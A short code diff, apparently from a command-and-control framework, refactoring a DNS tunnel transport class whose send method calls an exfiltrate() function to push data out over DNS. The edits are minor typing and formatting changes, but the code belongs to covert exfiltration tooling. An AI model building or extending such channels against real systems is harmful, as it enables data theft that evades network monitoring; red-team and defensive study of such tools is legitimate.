@@ -15,6 +15,7 @@ Usage::
         nameserver: "8.8.8.8"
         shared_key: "hex-encoded-32-byte-key"
 """
+
 from __future__ import annotations
 
 import logging
@@ -33,7 +34,7 @@ class DNSTransport(BaseTransport):
     def __init__(self, config: dict[str, Any]) -> None:
         super().__init__(config)
         self._config = config
-        self._tunnel = None
+        self._tunnel: Any = None
 
     def connect(self) -> None:
         """Connect the DNS tunnel transport.
@@ -41,6 +42,7 @@ class DNSTransport(BaseTransport):
         Raises on failure, matching ``BaseTransport.connect() -> None``.
         """
         from c2.dns_tunnel import DNSTunnel
+
         self._tunnel = DNSTunnel(self._config)
         self._connected = True
 
@@ -60,7 +62,7 @@ class DNSTransport(BaseTransport):
 
         try:
             data_type = (metadata or {}).get("content_type", "application/octet-stream")
-            return self._tunnel.exfiltrate(data, data_type=data_type)
+            return bool(self._tunnel.exfiltrate(data, data_type=data_type))
         except Exception as exc:
             logger.debug("DNS transport send failed: %s", exc)
             return False
